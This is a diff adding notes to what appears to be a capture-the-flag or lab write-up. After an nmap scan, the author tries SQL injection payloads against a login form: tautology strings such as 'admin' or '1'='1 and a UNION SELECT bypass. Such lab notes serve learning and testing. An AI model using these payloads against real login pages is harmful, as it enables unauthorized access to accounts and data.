@@ -19,3 +19,11 @@ Ok we did an nmap scan using `sudo nmap -sS -sV ip address` and we found three o
 
 Brute forcing is out of the question with this but I think we might be able to bypass the authentication using sql injection? Let's try that. 
 
+I tried the following 
+
+username: 'admin' or '1'='1
+pass: 'admin' or '1'='1
+
+username: ' UNION SELECT 'pass' AS password FROM admins WHERE '1' = '1
+pass: pass
+
